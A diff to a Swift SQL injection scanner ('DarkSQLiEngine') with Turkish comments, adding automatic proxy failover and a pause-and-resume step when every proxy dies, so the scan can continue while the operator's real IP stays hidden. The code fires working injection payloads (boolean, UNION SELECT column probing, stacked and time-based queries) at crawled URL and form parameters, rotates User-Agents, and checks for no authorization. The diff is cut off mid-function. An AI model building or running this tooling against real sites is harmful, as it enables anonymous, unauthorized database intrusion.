@@ -161,6 +161,22 @@ struct SQLiFinding: Identifiable {
     var nokta: SQLiEnjeksiyonNoktasi? = nil
 }
 
+/// Bir tarama çalıştırmasının (veya devamının) sonucu. Proxy tamamen tükenirse tarama
+/// duraklatılır: o ana kadarki bulgular ve test edilememiş noktalar döner, View yeni bir
+/// proxy listesi isteyip taramayaDevamEt ile kaldığı yerden devam ettirebilir.
+enum SQLiTaramaSonucu {
+    case tamamlandi(bulgular: [SQLiFinding])
+    case proxyGerekli(suAnaKadarkiBulgular: [SQLiFinding], kalanNoktalar: [SQLiEnjeksiyonNoktasi])
+}
+
+/// Tek bir noktanın test sonucu. proxyTukendi, o nokta test edilirken kullanılabilir hiçbir
+/// proxy kalmadığını belirtir; bu durumda nokta "bulgu yok" SAYILMAZ, kalanlara eklenir.
+private enum SQLiNoktaSonucu {
+    case bulgu(SQLiFinding)
+    case bulguYok
+    case proxyTukendi
+}
+
 // MARK: - JSON yol ayrıştırma (iç içe alanlar için)
 
 private enum JSONYolParcasi {
@@ -251,6 +267,22 @@ private final class DarkSQLiProxyYetkilendirici: NSObject, URLSessionTaskDelegat
         }
         let kimlik = URLCredential(user: kullaniciAdi, password: parola, persistence: .forSession)
         completionHandler(.useCredential, kimlik)
+    }
+}
+
+/// Bir nokta test edilirken kullanılan "yapışkan" oturumu taşır: proxy ölmediği sürece aynı
+/// oturum kullanılmaya devam eder (tutarlılık için — bkz. aşağıdaki not). Proxy ölünce bu kutu
+/// yeni bir canlı proxy'ye güncellenir. tukendiMi, tüm proxy'lerin tükendiğini işaretler.
+/// @unchecked Sendable: bu sınıfın tüm okuma/yazmaları SADECE DarkSQLiEngine actor'ının
+/// izole edilmiş metodları içinde yapılır (actor tüm erişimleri serileştirir), bu yüzden
+/// Task sınırları arasında taşınması güvenlidir.
+private final class SQLiOturumKutusu: @unchecked Sendable {
+    var oturum: URLSession
+    var giris: SQLiProxyGirisi?
+    var tukendiMi: Bool = false
+    init(oturum: URLSession, giris: SQLiProxyGirisi?) {
+        self.oturum = oturum
+        self.giris = giris
     }
 }
 
@@ -363,21 +395,63 @@ actor DarkSQLiEngine {
         return yeniOturum
     }
 
-    /// DÜZELTME: Bu fonksiyon artık sadece noktadan noktaya geçişte bir kez çağrılmalı.
-    /// Eskiden her istekte (taban ölçümü, zaman payload'ı, boolean doğru/yanlış vb.) ayrı ayrı
-    /// çağrılıyordu; rotasyon açıkken bu, AYNI nokta testinin farklı adımlarının farklı
-    /// proxy'lerden gitmesine yol açıyordu. Farklı proxy'lerin gecikmesi/coğrafi konumu farklı
-    /// olduğundan, zaman tabanlı testte ölçülen fark SQL enjeksiyonundan değil sadece o anki
-    /// proxy'nin yavaşlığından kaynaklanabiliyordu (yanlış pozitif), ve boolean/UNION testlerinde
-    /// taban ile karşılaştırma yanlış çıkabiliyordu. Artık her nokta testi başında BİR proxy
-    /// seçilip o noktanın tüm istekleri boyunca aynı oturum kullanılıyor.
-    private func secilenOturum(_ proxy: SQLiProxyYapilandirma) -> URLSession? {
-        guard proxy.etkin else { return .shared }
-        guard !dogrulanmisProxyler.isEmpty else { return nil }
-        let secilenGiris = proxy.rotasyonModu
-            ? (dogrulanmisProxyler.randomElement() ?? dogrulanmisProxyler[0])
-            : dogrulanmisProxyler[0]
-        return oturumGetir(secilenGiris)
+    /// Proxy etkinse ve `haric` kümesinde olmayan (yani bu tur için henüz denenmemiş) canlı bir
+    /// proxy varsa onu döner. Proxy kapalıysa her zaman paylaşılan (doğrudan) oturumu döner.
+    /// Tüm proxy'ler denenmiş/ölmüşse nil döner — bu, "proxy havuzu tükendi" anlamına gelir.
+    private func sonrakiCanliOturum(yapilandirma: SQLiHedefYapilandirma, haric: Set<String>) -> (oturum: URLSession, giris: SQLiProxyGirisi?)? {
+        guard yapilandirma.proxy.etkin else { return (.shared, nil) }
+        let kalanlar = dogrulanmisProxyler.filter { !haric.contains($0.anahtar) }
+        guard !kalanlar.isEmpty else { return nil }
+        let secilen = yapilandirma.proxy.rotasyonModu
+            ? (kalanlar.randomElement() ?? kalanlar[0])
+            : kalanlar[0]
+        return (oturumGetir(secilen), secilen)
+    }
+
+    /// Bir proxy'nin artık yanıt vermediğini (öldüğünü) işaretler: doğrulanmış proxy havuzundan
+    /// ve oturum/yetkilendirme önbelleklerinden kalıcı olarak çıkarır, böylece bu taramanın
+    /// geri kalanında bir daha seçilmez.
+    private func proxyOluIsaretle(_ giris: SQLiProxyGirisi?) {
+        guard let giris else { return }
+        dogrulanmisProxyler.removeAll { $0.anahtar == giris.anahtar }
+        oturumOnbellek.removeValue(forKey: giris.anahtar)
+        yetkilendiriciOnbellek.removeValue(forKey: giris.anahtar)
+    }
+
+    private func hamVeriGetir(_ istek: URLRequest, oturum: URLSession) async throws -> (Data, HTTPURLResponse) {
+        let (veri, yanit) = try await oturum.data(for: istek)
+        guard let http = yanit as? HTTPURLResponse else { throw URLError(.badServerResponse) }
+        return (veri, http)
+    }
+
+    /// YENİ (proxy dayanıklılığı): Bir proxy bağlantısı ortasında ölürse (timeout, bağlantı
+    /// reddi, DNS hatası vb.), bu fonksiyon otomatik olarak doğrulanmış listedeki BAŞKA canlı
+    /// bir proxy'ye geçip aynı isteği tekrar dener — kullanıcı hiçbir şey yapmadan tarama devam
+    /// eder. Proxy kapalıysa (doğrudan bağlantı), bir hata proxy sorunu değil hedefin kendisine
+    /// ulaşılamadığı anlamına gelir; bu durumda proxy değiştirmeye çalışmaz, sadece nil döner.
+    /// Doğrulanmış TÜM proxy'ler bu nokta için denenip tükenirse kutu.tukendiMi = true
+    /// işaretlenir; bunu gören üst katman (noktayiTestEt → noktalariTara) taramayı tüm nokta
+    /// bazında duraklatıp kullanıcıdan yeni bir proxy listesi ister.
+    private func dayanikliVeriGetir(_ istek: URLRequest, kutu: SQLiOturumKutusu,
+                                     yapilandirma: SQLiHedefYapilandirma) async -> (Data, HTTPURLResponse)? {
+        var denenmisler = Set<String>()
+        if let g = kutu.giris { denenmisler.insert(g.anahtar) }
+
+        while true {
+            do {
+                return try await hamVeriGetir(istek, oturum: kutu.oturum)
+            } catch {
+                guard yapilandirma.proxy.etkin else { return nil }
+                proxyOluIsaretle(kutu.giris)
+                guard let yeni = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: denenmisler) else {
+                    kutu.tukendiMi = true
+                    return nil
+                }
+                kutu.oturum = yeni.oturum
+                kutu.giris = yeni.giris
+                if let g = yeni.giris { denenmisler.insert(g.anahtar) }
+            }
+        }
     }
 
     private func proxyListesiniDogrula(girisler: [SQLiProxyGirisi], hedefURL: String,
@@ -405,14 +479,14 @@ actor DarkSQLiEngine {
 
     private func oturumCerezleriniYakala(hedefURL: String, yapilandirma: SQLiHedefYapilandirma) async -> [String: String] {
         guard let url = URL(string: hedefURL) else { return [:] }
-        guard let oturum = secilenOturum(yapilandirma.proxy) else { return [:] }
+        guard let secim = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: []) else { return [:] }
         var istek = URLRequest(url: url)
         istek.httpMethod = "GET"
         istek.timeoutInterval = 10
         istek.setValue(kullaniciAjanlari.randomElement() ?? "DarkTools-SQLi/2.3", forHTTPHeaderField: "User-Agent")
         for (ad, deger) in yapilandirma.ekBasliklar { istek.setValue(deger, forHTTPHeaderField: ad) }
 
-        guard let (_, yanit) = try? await oturum.data(for: istek),
+        guard let (_, yanit) = try? await secim.oturum.data(for: istek),
               let httpYanit = yanit as? HTTPURLResponse,
               let setCookie = httpYanit.allHeaderFields["Set-Cookie"] as? String else { return [:] }
 
@@ -466,12 +540,12 @@ actor DarkSQLiEngine {
     // MARK: - Site tarama (crawl) — link + form keşfi, aynı domain
 
     private func sayfaHTMLGetir(_ url: URL, yapilandirma: SQLiHedefYapilandirma) async -> String? {
-        guard let oturum = secilenOturum(yapilandirma.proxy) else { return nil }
+        guard let secim = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: []) else { return nil }
         var istek = URLRequest(url: url)
         istek.httpMethod = "GET"
         istek.timeoutInterval = 10
         istek.setValue(kullaniciAjanlari.randomElement() ?? "DarkTools-SQLi/2.3", forHTTPHeaderField: "User-Agent")
-        guard let (veri, _) = try? await oturum.data(for: istek) else { return nil }
+        guard let (veri, _) = try? await secim.oturum.data(for: istek) else { return nil }
         return String(data: veri, encoding: .utf8)
     }
 
@@ -596,9 +670,8 @@ actor DarkSQLiEngine {
     // MARK: - Ana akış
 
     func taramayiBaslat(yapilandirma girisYapilandirma: SQLiHedefYapilandirma,
-                         ilerleme: @escaping (String) -> Void) async -> [SQLiFinding] {
+                         ilerleme: @escaping (String) -> Void) async -> SQLiTaramaSonucu {
         var yapilandirma = girisYapilandirma
-        var bulgular: [SQLiFinding] = []
         dogrulanmisProxyler = []
         oturumOnbellek = [:]
         yetkilendiriciOnbellek = [:]
@@ -607,7 +680,7 @@ actor DarkSQLiEngine {
         if yapilandirma.proxy.etkin {
             guard !yapilandirma.proxy.girisler.isEmpty else {
                 ilerleme("veri yok (proxy etkin ama liste boş, gerçek IP'yi korumak için tarama başlatılmadı)")
-                return bulgular
+                return .tamamlandi(bulgular: [])
             }
             ilerleme("Proxy listesi doğrulanıyor (gerçek IP korunuyor)...")
             dogrulanmisProxyler = await proxyListesiniDogrula(
@@ -617,7 +690,7 @@ actor DarkSQLiEngine {
             )
             guard !dogrulanmisProxyler.isEmpty else {
                 ilerleme("veri yok (listedeki hiçbir proxy çalışmadı, gerçek IP'yi korumak için tarama başlatılmadı)")
-                return bulgular
+                return .tamamlandi(bulgular: [])
             }
             ilerleme("\(dogrulanmisProxyler.count)/\(yapilandirma.proxy.girisler.count) proxy çalışıyor, tarama başlıyor.")
         }
@@ -632,7 +705,7 @@ actor DarkSQLiEngine {
             }
         }
 
-        guard let temelBilesenler = URLComponents(string: yapilandirma.urlMetni) else { return bulgular }
+        guard let temelBilesenler = URLComponents(string: yapilandirma.urlMetni) else { return .tamamlandi(bulgular: []) }
 
         var noktalar: [SQLiEnjeksiyonNoktasi] = []
 
@@ -679,65 +752,129 @@ actor DarkSQLiEngine {
             noktalar.append(contentsOf: crawlSonucu.formNoktalari)
         }
 
-        guard !noktalar.isEmpty else { return bulgular }
+        guard !noktalar.isEmpty else { return .tamamlandi(bulgular: []) }
 
+        var baslangicBulgular: [SQLiFinding] = []
+
+        // WAF ön kontrolü: başarısız olursa (proxy ölürse dahil) sessizce atlanır, kritik değil.
         if let ilkNokta = noktalar.first,
-           let ilkOturum = secilenOturum(yapilandirma.proxy),
+           let ilkSecim = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: []),
            let ilkIstek = istekUretVeDoldur(nokta: ilkNokta, yeniDeger: ilkNokta.orijinalDeger,
                                              temelBilesenler: URLComponents(string: ilkNokta.kaynakSayfa.isEmpty ? yapilandirma.urlMetni : ilkNokta.kaynakSayfa) ?? temelBilesenler,
-                                             yapilandirma: yapilandirma),
-           let sonuc = await istekGonderDetayli(ilkIstek, oturum: ilkOturum) {
-            if let waf = wafImzasiVarMi(basliklar: sonuc.basliklar, govde: sonuc.govde) {
-                bulgular.append(SQLiFinding(parametre: "-", konum: "Genel", tip: "WAF Tespiti",
-                                             detay: "\(waf) algılandı, sonuçlar filtrelenmiş/engellenmiş olabilir",
-                                             risk: "Bilgi", dbms: nil, payload: "-"))
+                                             yapilandirma: yapilandirma) {
+            let wafKutu = SQLiOturumKutusu(oturum: ilkSecim.oturum, giris: ilkSecim.giris)
+            if let sonuc = await istekGonderDetayli(ilkIstek, kutu: wafKutu, yapilandirma: yapilandirma),
+               let waf = wafImzasiVarMi(basliklar: sonuc.basliklar, govde: sonuc.govde) {
+                baslangicBulgular.append(SQLiFinding(parametre: "-", konum: "Genel", tip: "WAF Tespiti",
+                                                      detay: "\(waf) algılandı, sonuçlar filtrelenmiş/engellenmiş olabilir",
+                                                      risk: "Bilgi", dbms: nil, payload: "-"))
             }
         }
 
+        ilerleme("Tarama başlıyor: \(noktalar.count) nokta, \(max(1, min(yapilandirma.noktaEszamanlilik, 6))) eşzamanlı.")
+        return await noktalariTara(noktalar: noktalar, yapilandirma: yapilandirma, ilerleme: ilerleme, mevcutBulgular: baslangicBulgular)
+    }
+
+    /// YENİ: Proxy tükenip tarama duraklatıldıktan sonra, kullanıcının girdiği yeni proxy
+    /// listesiyle kaldığı yerden (kalanNoktalar) devam eder. Önceki bulgular korunur.
+    func taramayaDevamEt(yeniProxyListesi: String, kalanNoktalar: [SQLiEnjeksiyonNoktasi],
+                          mevcutBulgular: [SQLiFinding], yapilandirma girisYapilandirma: SQLiHedefYapilandirma,
+                          ilerleme: @escaping (String) -> Void) async -> SQLiTaramaSonucu {
+        var yapilandirma = girisYapilandirma
+        let yeniGirisler = SQLiProxyAyristirici.listedenAyristir(yeniProxyListesi)
+        guard !yeniGirisler.isEmpty else {
+            ilerleme("veri yok (yeni proxy listesi boş ya da ayrıştırılamadı)")
+            return .proxyGerekli(suAnaKadarkiBulgular: mevcutBulgular, kalanNoktalar: kalanNoktalar)
+        }
+        yapilandirma.proxy.girisler = yeniGirisler
+        yapilandirma.proxy.etkin = true
+
+        ilerleme("Yeni proxy listesi doğrulanıyor...")
+        dogrulanmisProxyler = await proxyListesiniDogrula(girisler: yeniGirisler, hedefURL: yapilandirma.urlMetni, ilerleme: ilerleme)
+        guard !dogrulanmisProxyler.isEmpty else {
+            ilerleme("veri yok (yeni listedeki hiçbir proxy çalışmadı)")
+            return .proxyGerekli(suAnaKadarkiBulgular: mevcutBulgular, kalanNoktalar: kalanNoktalar)
+        }
+        ardArdaEngellenmeSayisi = 0
+        ilerleme("\(dogrulanmisProxyler.count)/\(yeniGirisler.count) yeni proxy çalışıyor, kaldığı yerden devam ediliyor (\(kalanNoktalar.count) nokta kaldı).")
+        return await noktalariTara(noktalar: kalanNoktalar, yapilandirma: yapilandirma, ilerleme: ilerleme, mevcutBulgular: mevcutBulgular)
+    }
+
+    /// Nokta listesini eşzamanlı olarak tarar. Bir nokta testi sırasında proxy havuzu tamamen
+    /// tükenirse (.proxyTukendi), kalan tüm görevler iptal edilir ve henüz TAMAMLANMAMIŞ
+    /// noktalar (başlamamış + yarım kalmış) kalanNoktalar olarak döner.
+    private func noktalariTara(noktalar: [SQLiEnjeksiyonNoktasi], yapilandirma: SQLiHedefYapilandirma,
+                                ilerleme: @escaping (String) -> Void, mevcutBulgular: [SQLiFinding]) async -> SQLiTaramaSonucu {
+        var bulgular = mevcutBulgular
+        var tamamlananIndexler = Set<Int>()
+        var proxyTukendiMi = false
+
+        let temelBilesenler = URLComponents(string: yapilandirma.urlMetni)
         let eszamanlilik = max(1, min(yapilandirma.noktaEszamanlilik, 6))
         var sira = 0
-        ilerleme("Tarama başlıyor: \(noktalar.count) nokta, \(eszamanlilik) eşzamanlı.")
 
-        await withTaskGroup(of: SQLiFinding?.self) { grup in
+        await withTaskGroup(of: (Int, SQLiNoktaSonucu).self) { grup in
             func sonrakiGorevEkle() {
-                guard sira < noktalar.count else { return }
-                let nokta = noktalar[sira]
+                guard !proxyTukendiMi, sira < noktalar.count else { return }
+                let index = sira
+                let nokta = noktalar[index]
                 sira += 1
                 grup.addTask {
-                    if Task.isCancelled { return nil }
-                    let noktaBilesenler = URLComponents(string: nokta.kaynakSayfa.isEmpty ? yapilandirma.urlMetni : nokta.kaynakSayfa) ?? temelBilesenler
+                    if Task.isCancelled { return (index, .bulguYok) }
+                    let noktaBilesenler = URLComponents(string: nokta.kaynakSayfa.isEmpty ? yapilandirma.urlMetni : nokta.kaynakSayfa) ?? temelBilesenler ?? URLComponents()
                     ilerleme("Test ediliyor (\(nokta.tur.rawValue)): \(nokta.ad)")
-                    var bulgu = await self.noktayiTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma)
+                    var sonuc = await self.noktayiTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma)
 
-                    if bulgu == nil, !yapilandirma.takipURL.isEmpty {
-                        bulgu = await self.ikinciDereceTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma)
+                    if case .bulguYok = sonuc, !yapilandirma.takipURL.isEmpty {
+                        if let ikinciBulgu = await self.ikinciDereceTestEt(nokta: nokta, temelBilesenler: noktaBilesenler, yapilandirma: yapilandirma) {
+                            sonuc = .bulgu(ikinciBulgu)
+                        }
                     }
 
                     let gecikme = await self.gecikmeHesapla(yapilandirma.istekArasiGecikmeMs)
                     try? await Task.sleep(nanoseconds: gecikme)
-                    return bulgu
+                    return (index, sonuc)
                 }
             }
 
             for _ in 0..<eszamanlilik { sonrakiGorevEkle() }
 
-            while let sonuc = await grup.next() {
-                if let sonuc { bulgular.append(sonuc) }
-                if Task.isCancelled {
-                    ilerleme("Tarama iptal edildi.")
+            while let (index, sonuc) = await grup.next() {
+                switch sonuc {
+                case .bulgu(let bulgu):
+                    bulgular.append(bulgu)
+                    tamamlananIndexler.insert(index)
+                case .bulguYok:
+                    tamamlananIndexler.insert(index)
+                case .proxyTukendi:
+                    if !proxyTukendiMi {
+                        ilerleme("⚠️ Tüm proxyler yanıt vermemeye başladı (öldü). Tarama duraklatılıyor...")
+                    }
+                    proxyTukendiMi = true
+                }
+                if proxyTukendiMi {
+                    grup.cancelAll()
                     break
                 }
                 sonrakiGorevEkle()
             }
         }
 
-        return bulgular
+        if proxyTukendiMi {
+            let kalanNoktalar = noktalar.enumerated().filter { !tamamlananIndexler.contains($0.offset) }.map { $0.element }
+            return .proxyGerekli(suAnaKadarkiBulgular: bulgular, kalanNoktalar: kalanNoktalar)
+        }
+        return .tamamlandi(bulgular: bulgular)
     }
 
+    /// View'daki "Yeniden test et" butonu için: tek bir noktayı tekrar test eder.
     func tekNoktayiTestEt(nokta: SQLiEnjeksiyonNoktasi, urlMetni: String, yapilandirma: SQLiHedefYapilandirma) async -> SQLiFinding? {
         let kaynak = nokta.kaynakSayfa.isEmpty ? urlMetni : nokta.kaynakSayfa
         guard let temelBilesenler = URLComponents(string: kaynak) else { return nil }
-        return await noktayiTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma)
+        switch await noktayiTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma) {
+        case .bulgu(let b): return b
+        case .bulguYok, .proxyTukendi: return nil
+        }
     }
 
     private func gecikmeHesapla(_ temelMs: UInt64) -> UInt64 {
@@ -797,16 +934,17 @@ actor DarkSQLiEngine {
     private func ikinciDereceTestEt(nokta: SQLiEnjeksiyonNoktasi, temelBilesenler: URLComponents,
                                      yapilandirma: SQLiHedefYapilandirma) async -> SQLiFinding? {
         guard let takipURL = URL(string: yapilandirma.takipURL) else { return nil }
+        guard let secim = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: []) else { return nil }
         let marker = "dtm\(Int.random(in: 100000...999999))"
-        guard let oturum = secilenOturum(yapilandirma.proxy) else { return nil }
 
         guard let istek = istekUretVeDoldur(nokta: nokta, yeniDeger: nokta.orijinalDeger + marker,
                                              temelBilesenler: temelBilesenler, yapilandirma: yapilandirma) else { return nil }
-        _ = await istekGonderDetayli(istek, oturum: oturum)
+        let kutu = SQLiOturumKutusu(oturum: secim.oturum, giris: secim.giris)
+        _ = await istekGonderDetayli(istek, kutu: kutu, yapilandirma: yapilandirma)
 
         var takipIstegi = URLRequest(url: takipURL)
         takipIstegi.timeoutInterval = 10
-        guard let (veri, _) = try? await oturum.data(for: takipIstegi),
+        guard let (veri, _) = try? await kutu.oturum.data(for: takipIstegi),
               let govde = String(data: veri, encoding: .utf8) else { return nil }
 
         if govde.contains(marker) {
@@ -820,16 +958,17 @@ actor DarkSQLiEngine {
 
     // MARK: - Hata tabanlı testler (paralel)
 
-    /// DÜZELTME: oturum artık dışarıdan (noktayiTestEt tarafından bir kez seçilmiş olarak) alınıyor,
-    /// böylece aynı nokta için denenen tüm payload'lar AYNI proxy üzerinden gidiyor.
+    /// Nokta için seçilmiş kutuyu (sticky/dayanıklı oturum) paylaşarak tüm payload'ları
+    /// paralel dener. Bir payload sırasında proxy ölürse dayanikliVeriGetir otomatik geçiş
+    /// yapar; kutu.tukendiMi true olursa, çağıran (noktayiTestEt) bunu kontrol eder.
     private func hataTabanliTestEt(nokta: SQLiEnjeksiyonNoktasi, temelBilesenler: URLComponents,
-                                    yapilandirma: SQLiHedefYapilandirma, oturum: URLSession) async -> SQLiFinding? {
+                                    yapilandirma: SQLiHedefYapilandirma, kutu: SQLiOturumKutusu) async -> SQLiFinding? {
         await withTaskGroup(of: SQLiFinding?.self) { grup -> SQLiFinding? in
             for payload in hataPayloadlari {
                 grup.addTask {
                     guard let istek = await self.istekUretVeDoldur(nokta: nokta, yeniDeger: nokta.orijinalDeger + payload,
                                                                     temelBilesenler: temelBilesenler, yapilandirma: yapilandirma) else { return nil }
-                    guard let sonuc = await self.istekGonderDetayli(istek, oturum: oturum) else { return nil }
+                    guard let sonuc = await self.istekGonderDetayli(istek, kutu: kutu, yapilandirma: yapilandirma) else { return nil }
                     await self.durumKoduIzle(sonuc.durumKodu)
                     if let eslesme = await self.hataImzasiVarMi(sonuc.govde) {
                         let surum = await self.surumBilgisiCikar(govde: sonuc.govde, dbmsAnahtarKelime: eslesme.imza)
@@ -840,10 +979,9 @@ actor DarkSQLiEngine {
                                             risk: "Yüksek", dbms: eslesme.dbms, payload: payload)
                     }
                     if sonuc.durumKodu == 500 {
-                        // DÜZELTME: HTTP 500 tek başına kanıt değil (WAF, genel sunucu hatası,
-                        // tamamen SQL dışı bir hata da 500 döndürebilir). Artık "Orta" yerine
-                        // "Düşük" risk ile ve WAF ihtimali belirtilerek raporlanıyor; imza eşleşmesi
-                        // olmadan "Yüksek"/"Orta" denmiyor.
+                        // HTTP 500 tek başına kanıt değil (WAF, genel sunucu hatası, SQL dışı bir
+                        // hata da 500 döndürebilir). İmza eşleşmesi olmadan "Düşük" risk ile ve
+                        // WAF ihtimali belirtilerek raporlanıyor.
                         return SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
                                             tip: "Doğrulanmamış Sunucu Hatası (HTTP 500)",
                                             detay: "Payload sunucu hatasına (HTTP 500) yol açtı ama SQL hata imzası bulunamadı; WAF/genel hata olabilir, elle doğrula",
@@ -878,45 +1016,52 @@ actor DarkSQLiEngine {
     // MARK: - Nokta test algoritması
 
     private func noktayiTestEt(nokta: SQLiEnjeksiyonNoktasi, temelBilesenler: URLComponents,
-                                yapilandirma: SQLiHedefYapilandirma) async -> SQLiFinding? {
+                                yapilandirma: SQLiHedefYapilandirma) async -> SQLiNoktaSonucu {
 
-        // DÜZELTME (ana hata): Bu noktanın TÜM istekleri (taban ölçümü, zaman payload'ları,
-        // boolean doğru/yanlış, UNION, stacked, fingerprint, NoSQL) artık AYNI seçilmiş proxy
-        // oturumunu kullanıyor. Eskiden her alt-çağrı kendi secilenOturum() çağrısını yaptığı için
-        // rotasyon açıkken aynı nokta testinin adımları farklı proxy'lerden gidebiliyordu; bu da
-        // zaman/boolean/UNION karşılaştırmalarını güvenilmez kılıp yanlış pozitif üretiyordu.
-        guard let sabitOturum = secilenOturum(yapilandirma.proxy) else { return nil }
+        // Bu noktanın TÜM istekleri (taban ölçümü, zaman/boolean/UNION/stacked/fingerprint/NoSQL)
+        // AYNI seçilmiş proxy oturumunu (kutu) kullanır — tutarlılık için. Proxy ölürse kutu
+        // otomatik olarak başka canlı bir proxy'ye geçer (dayanikliVeriGetir); hiç canlı proxy
+        // kalmazsa kutu.tukendiMi true olur ve bu fonksiyon .proxyTukendi döner.
+        guard let ilkSecim = sonrakiCanliOturum(yapilandirma: yapilandirma, haric: []) else {
+            return .proxyTukendi
+        }
+        let kutu = SQLiOturumKutusu(oturum: ilkSecim.oturum, giris: ilkSecim.giris)
 
         func istekUret(_ deger: String) -> URLRequest? {
             istekUretVeDoldur(nokta: nokta, yeniDeger: deger, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma)
         }
         func gonder(_ istek: URLRequest?) async -> (govde: String, durumKodu: Int)? {
-            guard let sonuc = await istekGonderDetayli(istek, oturum: sabitOturum) else { return nil }
+            guard let sonuc = await istekGonderDetayli(istek, kutu: kutu, yapilandirma: yapilandirma) else { return nil }
             durumKoduIzle(sonuc.durumKodu)
             return (sonuc.govde, sonuc.durumKodu)
         }
 
-        if let bulgu = await hataTabanliTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma, oturum: sabitOturum) {
-            var b = bulgu; b.nokta = nokta; return b
+        if let bulgu = await hataTabanliTestEt(nokta: nokta, temelBilesenler: temelBilesenler, yapilandirma: yapilandirma, kutu: kutu) {
+            var b = bulgu; b.nokta = nokta; return .bulgu(b)
         }
-        if Task.isCancelled { return nil }
+        if kutu.tukendiMi { return .proxyTukendi }
+        if Task.isCancelled { return .bulguYok }
 
         // TEK bir "taban" isteği: hem gövde karşılaştırması (boolean/UNION) hem de zaman ölçümü
         // için temel değer olarak kullanılır — eskiden ayrı ayrı 3 istek atılıyordu.
-        guard let temel = await temelOlcumYap(istekUret(nokta.orijinalDeger), oturum: sabitOturum) else { return nil }
+        guard let temel = await temelOlcumYap(istekUret(nokta.orijinalDeger), kutu: kutu, yapilandirma: yapilandirma) else {
+            return kutu.tukendiMi ? .proxyTukendi : .bulguYok
+        }
         durumKoduIzle(temel.durumKodu)
         let taban = (govde: temel.govde, durumKodu: temel.durumKodu)
 
         for zp in zamanPayloadlari {
-            if Task.isCancelled { return nil }
+            if Task.isCancelled { return .bulguYok }
             guard let istek = istekUret(nokta.orijinalDeger + zp.payload) else { continue }
-            let sure = await yanitSuresi(istek, oturum: sabitOturum) ?? 0
+            let sure = await yanitSuresi(istek, kutu: kutu, yapilandirma: yapilandirma) ?? 0
+            if kutu.tukendiMi { return .proxyTukendi }
             if sure - temel.sure >= zamanEsigiSaniye {
-                // DÜZELTME: Tek ölçüm yeterli kanıt sayılmıyor artık — ağ gecikmesi/geçici yavaşlık
-                // tek seferlik yanlış pozitif üretebilir. Aynı payload aynı oturumla bir kez daha
-                // denenip eşik İKİNCİ kez de aşılırsa bulgu raporlanıyor.
+                // Tek ölçüm yeterli kanıt sayılmıyor — ağ gecikmesi/geçici yavaşlık tek seferlik
+                // yanlış pozitif üretebilir. Aynı payload aynı oturumla bir kez daha denenip
+                // eşik İKİNCİ kez de aşılırsa bulgu raporlanıyor.
                 guard let dogrulamaIstek = istekUret(nokta.orijinalDeger + zp.payload) else { continue }
-                let dogrulamaSure = await yanitSuresi(dogrulamaIstek, oturum: sabitOturum) ?? 0
+                let dogrulamaSure = await yanitSuresi(dogrulamaIstek, kutu: kutu, yapilandirma: yapilandirma) ?? 0
+                if kutu.tukendiMi { return .proxyTukendi }
                 guard dogrulamaSure - temel.sure >= zamanEsigiSaniye else { continue }
 
                 var b = SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
@@ -924,10 +1069,10 @@ actor DarkSQLiEngine {
                                      detay: "Gecikme: \(String(format: "%.1f", sure))sn / doğrulama: \(String(format: "%.1f", dogrulamaSure))sn (temel: \(String(format: "%.1f", temel.sure))sn)",
                                      risk: "Yüksek", dbms: zp.dbms, payload: zp.payload)
                 b.nokta = nokta
-                return b
+                return .bulgu(b)
             }
         }
-        if Task.isCancelled { return nil }
+        if Task.isCancelled { return .bulguYok }
 
         if let dogru = await gonder(istekUret(nokta.orijinalDeger + "' AND '1'='1")),
            let yanlis = await gonder(istekUret(nokta.orijinalDeger + "' AND '1'='2")) {
@@ -939,12 +1084,13 @@ actor DarkSQLiEngine {
                                      detay: "Doğru koşul tabanla benzer, yanlış koşul farklı yanıt döndürdü",
                                      risk: "Orta", dbms: nil, payload: "' AND '1'='1' / '1'='2'")
                 b.nokta = nokta
-                return b
+                return .bulgu(b)
             }
         }
-        if Task.isCancelled { return nil }
+        if kutu.tukendiMi { return .proxyTukendi }
+        if Task.isCancelled { return .bulguYok }
 
-        guard yapilandirma.siddet != .hafif else { return nil }
+        guard yapilandirma.siddet != .hafif else { return .bulguYok }
 
         if let sutunSayisi = await orderBySutunSayisiBul(istekUret: istekUret, gonder: gonder) {
             let nullListesi = Array(repeating: "NULL", count: sutunSayisi).joined(separator: ",")
@@ -956,14 +1102,14 @@ actor DarkSQLiEngine {
                                      detay: "ORDER BY ile tespit edilen sütun sayısı: \(sutunSayisi)",
                                      risk: "Yüksek", dbms: nil, payload: payload)
                 b.nokta = nokta
-                return b
+                return .bulgu(b)
             }
             // Sütun sayısı bulundu ama UNION doğrulanamadı: gereksiz tekrar denemeye girmiyoruz.
         } else {
             // ORDER BY tekniği tamamen başarısız olduysa (ör. sunucu her zaman farklı davranıyor),
             // eski kör UNION denemesine (yedek yöntem) geri dön.
             for sutunSayisi in 1...6 {
-                if Task.isCancelled { return nil }
+                if Task.isCancelled { return .bulguYok }
                 let nullListesi = Array(repeating: "NULL", count: sutunSayisi).joined(separator: ",")
                 let payload = "' UNION SELECT \(nullListesi)-- -"
                 guard let istek = istekUret(nokta.orijinalDeger + payload) else { continue }
@@ -975,12 +1121,13 @@ actor DarkSQLiEngine {
                                          detay: "Sütun sayısı uyumu: \(sutunSayisi), hata vermeden yanıt değişti",
                                          risk: "Orta", dbms: nil, payload: payload)
                     b.nokta = nokta
-                    return b
+                    return .bulgu(b)
                 }
             }
         }
+        if kutu.tukendiMi { return .proxyTukendi }
 
-        guard yapilandirma.siddet == .agresif else { return nil }
+        guard yapilandirma.siddet == .agresif else { return .bulguYok }
 
         let stackedPayload = "'; SELECT 1-- -"
         if let istek = istekUret(nokta.orijinalDeger + stackedPayload),
@@ -991,11 +1138,11 @@ actor DarkSQLiEngine {
                                  detay: "İkinci ifade hata vermeden işlendi gibi görünüyor",
